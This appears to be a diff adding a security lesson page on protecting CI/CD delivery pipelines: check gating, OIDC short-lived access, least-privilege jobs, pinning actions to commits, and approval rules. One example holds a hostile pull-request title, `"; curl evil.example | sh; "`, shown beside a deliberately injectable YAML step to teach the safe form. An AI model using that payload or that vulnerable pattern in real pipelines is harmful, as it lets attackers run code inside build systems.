@@ -1,0 +1,228 @@
+---
+title: Secure delivery
+description: How to protect the pipeline that may change production, with checks that block for good reasons, access that lasts for minutes, and clear rules about who may approve.
+level: intermediate
+minutes: 20
+checked: 2026-12-28
+---
+
+In March 2025, attackers took over a small helper that more than 23,000 repositories used in their pipelines. It listed the files of a
+change. The attackers moved the existing version tags of the helper to a new commit. Whoever had written “use version 44.5.1” now ran their
+code. It searched the memory of the build machine for passwords and printed them into the log.
+
+The victims had changed nothing. Their pipelines trusted a name, and the thing behind the name was exchanged.
+
+A pipeline reads all your code, holds access to production, and runs programs written by strangers. **Secure delivery** has two halves: checks **in**
+the pipeline, which find weaknesses in your product, and protection **of** the pipeline, so that nobody uses it as a way in.
+
+After this lesson you can:
+
+- decide which check may stop a change, and which only reports;
+- replace stored passwords in a pipeline with access that ends after minutes;
+- set rules for who may approve, and for emergencies.
+
+You should know what a [delivery pipeline](./delivery-pipelines.mdx) is. How to prove where a program was built, with signatures and lists of components, is in [Software supply-chain
+security](../networking-and-security/infrastructure-and-supply-chain-security.mdx).
+
+## Which checks may stop a change?
+
+It is tempting to add every scanner and to block everything they find. After a month, each change has 60 findings, and somebody has built a button
+to skip them all. A check that everyone skips protects nobody.
+
+So block only if all three answers are yes:
+
+1. **Is it almost certainly true?** Few false alarms.
+2. **Is it dangerous enough?** You would really not release with it.
+3. **Can the author fix it now**, in this change?
+
+| Check                                               | When                                   | Block?                                                   |
+| --------------------------------------------------- | -------------------------------------- | -------------------------------------------------------- |
+| Passwords and keys in the code                      | Before the commit, and at each change  | Yes, always                                              |
+| Known weaknesses in libraries                       | At each change, and **daily** for what runs | Yes, if serious, reachable and a repair exists      |
+| Dangerous patterns in your own code                 | At each change                         | Only rules that have proven to be exact                  |
+| Insecure settings in [infrastructure code](./infrastructure-as-code.mdx) | Before it is applied | Yes, for clear cases such as public storage            |
+| Weaknesses in the finished image                    | After the build, and daily             | As with libraries                                        |
+| Attacks from outside on the running test system     | At night                               | No, but serious findings stop the next release           |
+
+What each kind of test can find is explained in [Application
+security](../networking-and-security/application-security.mdx#which-test-finds-which-mistake).
+
+Why daily, if the code did not change? Because the knowledge changes. A library that was clean on Monday can have a known weakness on Thursday. How to
+decide what is urgent is the subject of [Finding and fixing weaknesses](../networking-and-security/vulnerability-management.mdx).
+
+**Introduce a new check in three steps.** First it only reports. Then the team removes the false alarms and old findings. Only then does it block. And give each
+exception an owner and an end date.
+
+Checks also cost time. If five of them take 2 minutes each, one after the other, that is 10 minutes for each change. Side by side, it is 2.
+
+Even with all checks green, the program is not proven to be secure. Scanners know patterns. They do not notice that every customer can read the invoices of all
+others. For that you need people who [think like an attacker](../networking-and-security/threat-modeling.mdx) before the code is written.
+
+## No stored keys
+
+Many pipelines hold a cloud key as a stored secret. It is valid for years, it opens a lot, and each step of the pipeline can try to read it. In the attack
+above, exactly such secrets ended up in the logs.
+
+The better way needs no stored key. The pipeline has [an identity of its
+own](../networking-and-security/identity-and-access-management.mdx#services-need-an-identity-too), proves it, and gets access for a short time.
+This is often called **workload identity federation**, and it uses the standard OpenID Connect (OIDC).
+
+```mermaid title="Access for one job, without a stored key"
+sequenceDiagram
+  participant J as Job in the pipeline
+  participant I as Pipeline service
+  participant C as Cloud
+  J->>I: who am I?
+  I-->>J: signed statement: repository shop, environment production
+  J->>C: the statement, and the role I want
+  C->>C: signature good? does it fit the rule for this role?
+  C-->>J: access, ends by itself after a short time
+  J->>C: deploy
+```
+
+GitHub Actions and GitLab can make such statements. AWS, Azure and Google Cloud accept them. If somebody steals this access, it is worthless a little later.
+
+**The rule in the cloud is now your lock.** It says which statement may have which role. Compare:
+
+| Rule                                                    | Who gets in?                                                     |
+| ------------------------------------------------------- | ---------------------------------------------------------------- |
+| Any repository of our organization                      | Also the experiment that a trainee created yesterday             |
+| Repository `shop`, any branch                           | Everyone who may create a branch there, without a review         |
+| Repository `shop`, environment `production`             | Only jobs that passed the protection of this environment         |
+
+Take the last one, and test that a job from another branch is refused.
+
+One detail for GitHub: repositories created after 15 July 2026 name themselves with fixed numbers beside the names, such as
+`repo:octo-org@123456/octo-repo@456789:…`. Older ones do so after a rename, or if you choose it. A rule written for the old form does not fit then. The numbers have a purpose. If
+an organization is deleted and a stranger takes its name, he does not get its access.
+
+### Each job gets only what it needs
+
+Divide the work, so that a taken-over step finds little:
+
+- **Test jobs** read the code, and nothing else. They run the most foreign programs.
+- **The build job** may write to the registry, and not to production.
+- **The release job** may change production, and runs no foreign tools. With [GitOps](./gitops.mdx), the pipeline does not even need this access.
+
+In GitHub Actions, set the built-in token to “read only” for everything, and allow more for a single job.
+
+## Foreign code in your pipeline
+
+**Fix the version of each helper.** A tag can be moved, as in March 2025. A **commit**, written with its full number, cannot. GitHub now also has
+a lock file for workflows. It fixes the helpers and the helpers used by them. Let a tool propose updates, and look at them before you accept.
+
+**Fresh machines.** Run each job on a new machine that is deleted afterwards. Otherwise one job can leave something behind for the next.
+
+**Proposals from strangers get no secrets.** In a public project, anyone can propose a change, and your pipeline runs it to test it. So it must be able to do
+nothing except test.
+
+**Text from outside is not a command.** Suppose a step prints the title of a proposal:
+
+```yaml
+# Dangerous: the title becomes part of the command
+- run: echo "Checking ${{ github.event.pull_request.title }}"
+
+# Safe: the title stays data
+- run: echo "Checking $TITLE"
+  env:
+    TITLE: ${{ github.event.pull_request.title }}
+```
+
+With the title `"; curl evil.example | sh; "`, the first step would download and run a foreign program. This is the same mistake as [input that becomes a
+command](../networking-and-security/application-security.mdx#how-input-becomes-a-command).
+
+## Who may approve?
+
+One simple rule carries most of the weight: **nobody can bring a change to production alone.** That stops a stolen account as well as a bad day.
+
+- **Code:** one other person approves. If new code is added after the approval, it must be given again.
+- **The pipeline itself, and access rules:** the owners of the platform approve as well. Whoever can change the checks can switch them off.
+- **Production:** either automatic, if all checks have passed, or a named group. The person who started the release does not count as the second one.
+
+Check whether your tool really enforces this. In GitHub, for example, you can require reviewers for an environment, but preventing people from approving their own release is a
+separate switch.
+
+**The emergency way.** At three in the morning, one person may have to act alone. Allow it: with a special account that raises an alarm at every use, records everything, and
+leads to a review the next day. If there is no such way, people will invent one, and you will not hear about it.
+
+## Where to begin
+
+Suppose a team has stored keys, helpers with tags, and no scanner. This order brings the most protection for each day of work:
+
+1. **Remove the stored cloud keys.** This ends the largest damage.
+2. **Reduce the rights of each job**, and fix the versions of helpers.
+3. **Block passwords in code.** Make those that you find invalid.
+4. **Require a second person** for code and for the pipeline.
+5. **Then** add scanners, one at a time.
+
+Most teams begin with the fifth.
+
+### Common mistakes
+
+- **A check that only asks whether the scanner ran.** It must look at the result.
+- **Deleting a leaked key from the code and leaving it valid.** Make it invalid first.
+- **Logs that everyone can read.** Pipelines try to hide secrets in logs, but a changed form slips through. The attackers used exactly this.
+- **Protecting the main branch, but not the definition of the pipeline.**
+
+## Check yourself
+
+<Quiz
+  question="A scanner finds 400 possible weaknesses in old code, many of them false alarms. What do you do with it in the pipeline?"
+  options={[
+    {text: 'Block each change until all 400 are repaired.', why: 'Then nobody can release, not even a security repair. Soon the check will be switched off.'},
+    {text: 'Leave it out, because of the false alarms.', why: 'Then you also lose the real findings. A few of its rules may be exact.'},
+    {
+      text: 'Block only exact rules, and only for new findings.',
+      correct: true,
+      why: 'The number stops growing at once, authors get findings that they can fix, and you work through the old ones by risk.',
+    },
+  ]}
+/>
+
+<Quiz
+  question="Your pipeline uses short-lived access. The rule in the cloud says: any repository of our organization. What is the problem?"
+  options={[
+    {
+      text: 'Every repository in it can take over the role.',
+      correct: true,
+      why: 'A forgotten test project becomes a way to production. Name the exact repository and environment.',
+    },
+    {text: 'None, because the access ends after a short time.', why: 'A few minutes are enough, and the attacker can ask again.'},
+    {text: 'The access is too short for long releases.', why: 'You can adjust the time. The question here is who gets it.'},
+  ]}
+/>
+
+<Quiz
+  question="You use a helper from the internet as “helper@v4”. Why is that a risk?"
+  options={[
+    {text: 'Version 4 may be too old.', why: 'Possible, but the greater danger is that it changes without your knowledge.'},
+    {
+      text: 'Somebody can move the tag v4 to other code.',
+      correct: true,
+      why: 'This happened in March 2025. The full number of a commit always means the same code.',
+    },
+    {text: 'Helpers from the internet are always malicious.', why: 'Most are useful. You only need to know exactly which code you run.'},
+  ]}
+/>
+
+## Sources
+
+All were checked on 28 December 2026.
+
+- GitHub Advisory Database, [CVE-2025-30066](https://github.com/advisories/ghsa-mrrh-fwg8-r2c3): the attack of March 2025.
+- GitHub, [Secure use reference](https://docs.github.com/en/actions/reference/security/secure-use): fixed commits, small rights, text from outside,
+  and fresh machines.
+- GitHub, [Workflow dependency lockfiles](https://docs.github.com/en/actions/concepts/security/workflow-dependency-lockfiles).
+- GitHub, [OpenID Connect reference](https://docs.github.com/en/actions/reference/security/oidc): the statement, and the new form since July 2026.
+- GitHub, [Deployments and environments](https://docs.github.com/en/actions/reference/workflows-and-actions/deployments-and-environments): reviewers, and
+  the switch against approving your own release.
+- AWS, [Create a role for OpenID Connect](https://docs.aws.amazon.com/IAM/latest/UserGuide/id_roles_create_for-idp_oidc.html): limiting a role to one
+  repository and branch.
+- DORA, [Pervasive security](https://dora.dev/capabilities/pervasive-security/): automatic checks in daily work.
+- OWASP, [Top 10 CI/CD Security Risks](https://owasp.org/www-project-top-10-ci-cd-security-risks/): a checklist for the pipeline itself.
+
+Checked on 27 November 2026:
+
+- GitLab, [ID tokens](https://docs.gitlab.com/ci/secrets/id_token_authentication/); Microsoft, [Workload identity
+  federation](https://learn.microsoft.com/en-us/entra/workload-id/workload-identity-federation); Google Cloud, [Workload Identity
+  Federation](https://cloud.google.com/iam/docs/workload-identity-federation).
